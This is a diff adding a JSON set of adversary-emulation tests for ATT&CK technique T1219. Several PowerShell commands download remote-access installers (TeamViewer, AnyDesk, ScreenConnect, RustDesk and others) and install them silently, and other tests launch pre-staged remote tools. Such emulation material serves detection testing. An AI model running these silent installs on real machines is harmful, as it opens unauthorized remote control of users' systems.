@@ -1,0 +1,97 @@
+{
+  "ID": "T1219",
+  "Title": "Remote Access Software",
+  "Description": "This technique covers downloading and running legitimate remote access and remote desktop software (such as TeamViewer, AnyDesk, LogMeIn, GoToAssist, ScreenConnect, Ammyy Admin, RemotePC, NetSupport, UltraViewer, UltraVNC, MSP360 Connect, RustDesk, Splashtop, and Quick Assist) to establish unauthorized command and control or remote access to a victim machine.",
+  "atomic_tests": [
+    {
+      "title": "TeamViewer Files Detected Test on Windows",
+      "auto_generated_guid": "8ca3b96d-8983-4a7f-b125-fc98cc0a2aa0",
+      "description": "Downloads and silently installs the TeamViewer installer, then launches TeamViewer.",
+      "command": "Invoke-WebRequest -OutFile C:\\Users\\$env:username\\Desktop\\TeamViewer_Setup.exe https://download.teamviewer.com/download/TeamViewer_Setup.exe\n$file1 = \"C:\\Users\\\" + $env:username + \"\\Desktop\\TeamViewer_Setup.exe\"\nStart-Process -Wait $file1 /S; \nStart-Process 'C:\\Program Files (x86)\\TeamViewer\\TeamViewer.exe'\n"
+    },
+    {
+      "title": "AnyDesk Files Detected Test on Windows",
+      "auto_generated_guid": "6b8b7391-5c0a-4f8c-baee-78d8ce0ce330",
+      "description": "Downloads and silently runs the AnyDesk installer executable.",
+      "command": "Invoke-WebRequest -OutFile C:\\Users\\$env:username\\Desktop\\AnyDesk.exe https://download.anydesk.com/AnyDesk.exe\n$file1 = \"C:\\Users\\\" + $env:username + \"\\Desktop\\AnyDesk.exe\"\nStart-Process $file1 /S;\n"
+    },
+    {
+      "title": "LogMeIn Files Detected Test on Windows",
+      "auto_generated_guid": "d03683ec-aae0-42f9-9b4c-534780e0f8e1",
+      "description": "Downloads and silently installs the LogMeIn Ignition MSI package, then launches the LogMeIn client.",
+      "command": "Invoke-WebRequest -OutFile C:\\Users\\$env:username\\Desktop\\LogMeInIgnition.msi https://secure.logmein.com/LogMeInIgnition.msi\n$file1 = \"C:\\Users\\\" + $env:username + \"\\Desktop\\LogMeInIgnition.msi\"\nStart-Process -Wait $file1 /quiet;\nStart-Process 'C:\\Program Files (x86)\\LogMeIn Ignition\\LMIIgnition.exe' \"/S\"\n"
+    },
+    {
+      "title": "GoToAssist Files Detected Test on Windows",
+      "auto_generated_guid": "1b72b3bd-72f8-4b63-a30b-84e91b9c3578",
+      "description": "Downloads the GoToAssist installer via a launcher token URL and silently runs it.",
+      "command": "Invoke-WebRequest -OutFile C:\\Users\\$env:username\\Downloads\\GoToAssist.exe \"https://launch.getgo.com/launcher2/helper?token=e0-FaCddxmtMoX8_cY4czssnTeGvy83ihp8CLREfvwQshiBW0_RcbdoaEp8IA-Qn8wpbKlpGIflS-39gW6RuWRM-XHwtkRVMLBsp5RSKp-a3PBM-Pb1Fliy73EDgoaxr-q83WtXbLKqD7-u3cfDl9gKsymmhdkTGsXcDXir90NqKj92LsN_KpyYwV06lIxsdRekhNZjNwhkWrBa_hG8RQJqWSGk6tkZLVMuMufmn37eC2Cqqiwq5bCGnH5dYiSUUsklSedRLjh4N46qPYT1bAU0qD25ZPr-Kvf4Kzu9bT02q3Yntj02ZA99TxL2-SKzgryizoopBPg4Ilfo5t78UxKTYeEwo4etQECfkCRvenkTRlIHmowdbd88zz7NiccXnbHJZehgs6_-JSVjQIdPTXZbF9T5z44mi4BQYMtZAS3DE86F0C3D4Tcd7fa5F6Ve8rQWt7pvqFCYyiJAailslxOw0LsGyFokoy65tMF980ReP8zhVcTKYP8s8mhGXihUQJQPNk20Sw&downloadTrigger=restart&renameFile=1\"\n$file1 = \"C:\\Users\\\" + $env:username + \"\\Downloads\\GoToAssist.exe\"\nStart-Process $file1 /S;\n"
+    },
+    {
+      "title": "ScreenConnect Application Download and Install on Windows",
+      "auto_generated_guid": "4a18cc4e-416f-4966-9a9d-75731c4684c0",
+      "description": "Downloads the ScreenConnect MSI installer and quietly installs it via msiexec.",
+      "command": "$installer = \"C:\\Users\\$env:username\\Downloads\\ScreenConnect.msi\"\nInvoke-WebRequest -OutFile $installer \"https://d1kuyuqowve5id.cloudfront.net/ScreenConnect_25.1.10.9197_Release.msi\"\nmsiexec /i $installer /qn\n"
+    },
+    {
+      "title": "Ammyy Admin Software Execution",
+      "auto_generated_guid": "0ae9e327-3251-465a-a53b-485d4e3f58fa",
+      "description": "Launches a pre-staged Ammyy Admin remote desktop executable.",
+      "command": "Start-Process \"#{Ammyy_Admin_Path}\"\n"
+    },
+    {
+      "title": "RemotePC Software Execution",
+      "auto_generated_guid": "fbff3f1f-b0bf-448e-840f-7e1687affdce",
+      "description": "Launches a pre-staged RemotePC remote access executable.",
+      "command": "Start-Process \"#{RemotePC_Path}\"\n"
+    },
+    {
+      "title": "NetSupport - RAT Execution",
+      "auto_generated_guid": "ecca999b-e0c8-40e8-8416-ad320b146a75",
+      "description": "Silently installs a pre-staged NetSupport remote access tool installer.",
+      "command": "Start-Process \"#{NetSupport_Path}\" -ArgumentList \"/S /v/qn\"\n"
+    },
+    {
+      "title": "UltraViewer - RAT Execution",
+      "auto_generated_guid": "19acf63b-55c4-4b6a-8552-00a8865105c8",
+      "description": "Silently installs a pre-staged UltraViewer installer and launches the UltraViewer desktop client.",
+      "command": "Start-Process -Wait -FilePath \"#{UltraViewer_Path}\" -Argument \"/silent\" -PassThru\nStart-Process 'C:\\Program Files (x86)\\UltraViewer\\UltraViewer_Desktop.exe'\n"
+    },
+    {
+      "title": "UltraVNC Execution",
+      "auto_generated_guid": "42e51815-a6cc-4c75-b970-3f0ff54b610e",
+      "description": "Launches the UltraVNC viewer executable from its installed location.",
+      "command": "Start-Process #{UltraVNC_Viewer_Path}\n"
+    },
+    {
+      "title": "MSP360 Connect Execution",
+      "auto_generated_guid": "b1b8128b-c5d4-4de9-bf70-e60419274562",
+      "description": "Launches the MSP360 Connect remote access client executable.",
+      "command": "Start-Process #{MSP360_Connect_Path}\n"
+    },
+    {
+      "title": "RustDesk Files Detected Test on Windows",
+      "auto_generated_guid": "f1641ba9-919a-4323-b74f-33372333bf0e",
+      "description": "Downloads the RustDesk installer to the desktop and silently runs it.",
+      "command": "$file = Join-Path $env:USERPROFILE \"Desktop\\rustdesk-1.2.3-1-x86_64.exe\"\nInvoke-WebRequest  -OutFile $file https://github.com/rustdesk/rustdesk/releases/download/1.2.3-1/rustdesk-1.2.3-1-x86_64.exe\nStart-Process -FilePath $file \"/S\"\n"
+    },
+    {
+      "title": "Splashtop Execution",
+      "auto_generated_guid": "b025c580-029e-4023-888d-a42710d76934",
+      "description": "Launches the Splashtop remote access client executable.",
+      "command": "Start-Process \"#{Splashtop_Path}\"\n"
+    },
+    {
+      "title": "Splashtop Streamer Execution",
+      "auto_generated_guid": "3e1858ee-3550-401c-86ec-5e70ed79295b",
+      "description": "Launches the installed Splashtop Streamer server executable to enable unattended remote access.",
+      "command": "Start-Process -FilePath \"C:Program Files (x86)\\Splashtop\\Splashtop Remote\\Server\\#{srserver_exe}\""
+    },
+    {
+      "title": "Microsoft App Quick Assist Execution",
+      "auto_generated_guid": "1aea6d15-70f1-4b4e-8b02-397b5d5ffe75",
+      "description": "Launches the Microsoft Quick Assist Store app via its AppsFolder shell path.",
+      "command": "Start-Process \"shell:AppsFolder\\MicrosoftCorporationII.QuickAssist_8wekyb3d8bbwe!App\""
+    }
+  ]
+}
